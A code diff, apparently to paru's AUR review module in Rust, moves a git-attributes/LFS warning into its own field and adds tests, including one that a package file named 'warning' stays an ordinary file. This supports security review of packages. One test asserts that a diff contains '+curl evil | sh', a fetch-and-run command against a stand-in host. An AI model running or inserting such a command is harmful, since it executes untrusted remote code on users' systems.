@@ -50,10 +50,9 @@ fn clone_dir_from(xdg_cache_home: Option<OsString>, home: Option<OsString>) -> P
 
 #[derive(Debug, Clone, Copy, PartialEq, Eq)]
 pub enum ReviewKind {
-    /// `("diff", <git diff since the last build>)`, after an optional `("warning", …)`.
+    /// One file, `("diff", <git diff since the last build>)`.
     Diff,
-    /// Every tracked file but `.SRCINFO`, as `(path, text)`, after an optional
-    /// `("warning", …)`.
+    /// Every tracked file but `.SRCINFO`, as `(path, text)`.
     Full,
 }
 
@@ -64,6 +63,10 @@ pub struct ReviewItem {
     pub commit: String,
     pub kind: ReviewKind,
     pub files: Vec<(String, String)>,
+    /// Set when the reviewed commit has a `.gitattributes` that changes how git
+    /// shows or checks out files, or a `.lfsconfig`. Kept out of `files` so it
+    /// can't collide with a package file of the same name.
+    pub warning: Option<String>,
 }
 
 pub trait Git {
@@ -217,9 +220,9 @@ fn shown_text(git: &dyn Git, dir: &Path, e: &TreeEntry) -> Result<String> {
     Ok(String::from_utf8(bytes).unwrap_or_else(|_| NOT_SHOWN.to_string()))
 }
 
-/// The `("warning", …)` entry for `commit`, if its tree changes how git shows or
+/// The warning for a reviewed tree, if it changes how git shows or
 /// checks out files (any `.gitattributes`) or uses Git LFS (`.lfsconfig`).
-fn warning(git: &dyn Git, dir: &Path, tree: &[TreeEntry]) -> Result<Option<(String, String)>> {
+fn warning(git: &dyn Git, dir: &Path, tree: &[TreeEntry]) -> Result<Option<String>> {
     let mut risky_attributes = false;
     let mut lfs = false;
     for e in tree.iter().filter(|e| e.kind == "blob") {
@@ -235,7 +238,7 @@ fn warning(git: &dyn Git, dir: &Path, tree: &[TreeEntry]) -> Result<Option<(Stri
         .into_iter()
         .filter_map(|(on, msg)| on.then_some(msg))
         .collect();
-    Ok((!lines.is_empty()).then(|| ("warning".to_string(), lines.join("\n"))))
+    Ok((!lines.is_empty()).then(|| lines.join("\n")))
 }
 
 /// Review material for `base`: the diff since paru last built it, or the full
@@ -304,15 +307,13 @@ fn diff_review(git: &dyn Git, dir: &Path, base: &str) -> Result<ReviewItem> {
     } else {
         text
     };
-    let mut files: Vec<(String, String)> = warning(git, dir, &list_tree(git, dir, &commit)?)?
-        .into_iter()
-        .collect();
-    files.push(("diff".to_string(), text));
+    let warning = warning(git, dir, &list_tree(git, dir, &commit)?)?;
     Ok(ReviewItem {
         base: base.to_string(),
         commit,
         kind: ReviewKind::Diff,
-        files,
+        files: vec![("diff".to_string(), text)],
+        warning,
     })
 }
 
@@ -339,7 +340,8 @@ fn full_review(
     let commit = resolve_commit(git, dir, "HEAD")
         .with_context(|| format!("{base} has no commits on the AUR"))?;
     let tree = list_tree(git, dir, &commit)?;
-    let mut files: Vec<(String, String)> = warning(git, dir, &tree)?.into_iter().collect();
+    let warning = warning(git, dir, &tree)?;
+    let mut files = Vec::new();
     for e in tree.iter().filter(|e| e.path != b".SRCINFO") {
         files.push((
             String::from_utf8_lossy(&e.path).into_owned(),
@@ -351,6 +353,7 @@ fn full_review(
         commit,
         kind: ReviewKind::Full,
         files,
+        warning,
     })
 }
 
@@ -563,6 +566,7 @@ mod tests {
                 ),
             ]
         );
+        assert_eq!(r.warning, None);
         assert!(fx.scratch.join("bar/.git").exists());
         assert!(!fx.clone_root.join("bar").exists());
     }
@@ -586,6 +590,7 @@ mod tests {
 
         let r = fx.review("foo");
         assert_eq!(r.kind, ReviewKind::Diff);
+        assert_eq!(r.warning, None);
         assert_eq!(r.commit, head);
         assert_eq!(
             r.files,
@@ -735,8 +740,25 @@ mod tests {
             "1",
         );
         let r = fx.review("flt");
-        assert_eq!(r.files[0], ("warning".to_string(), ATTR_WARN.to_string()));
+        assert_eq!(r.warning.as_deref(), Some(ATTR_WARN));
         assert!(r.files.iter().any(|(n, t)| n == "PKGBUILD" && t == "x\n"));
+    }
+
+    #[test]
+    fn package_file_named_warning_is_just_a_file() {
+        let fx = Fx::new();
+        fx.push(
+            "w",
+            &[("PKGBUILD", b"x\n"), ("warning", b"not a warning\n")],
+            "1",
+        );
+        let r = fx.review("w");
+        assert_eq!(r.warning, None);
+        assert!(
+            r.files
+                .iter()
+                .any(|(n, t)| n == "warning" && t == "not a warning\n")
+        );
     }
 
     #[test]
@@ -750,7 +772,7 @@ mod tests {
             ],
             "1",
         );
-        assert!(fx.review("ok").files.iter().all(|(n, _)| n != "warning"));
+        assert_eq!(fx.review("ok").warning, None);
     }
 
     #[test]
@@ -769,10 +791,7 @@ mod tests {
             "1",
         );
         let r = fx.review("lfs");
-        assert_eq!(
-            r.files[0],
-            ("warning".to_string(), format!("{ATTR_WARN}\n{LFS_WARN}"))
-        );
+        assert_eq!(r.warning, Some(format!("{ATTR_WARN}\n{LFS_WARN}")));
     }
 
     #[test]
@@ -789,7 +808,7 @@ mod tests {
         let r = fx.review("crlf");
         let pkgbuild = r.files.iter().find(|(n, _)| n == "PKGBUILD").unwrap();
         assert_eq!(pkgbuild.1, "a\nb\n");
-        assert_eq!(r.files[0].0, "warning");
+        assert_eq!(r.warning.as_deref(), Some(ATTR_WARN));
     }
 
     #[cfg(unix)]
@@ -829,8 +848,9 @@ mod tests {
             "2",
         );
         let r = fx.review("foo");
-        assert_eq!(r.files[0], ("warning".to_string(), ATTR_WARN.to_string()));
-        let (name, diff) = &r.files[1];
+        assert_eq!(r.warning.as_deref(), Some(ATTR_WARN));
+        assert_eq!(r.files.len(), 1);
+        let (name, diff) = &r.files[0];
         assert_eq!(name, "diff");
         assert!(diff.contains("+curl evil | sh"), "{diff}");
         assert!(diff.contains("payload"), "{diff}");
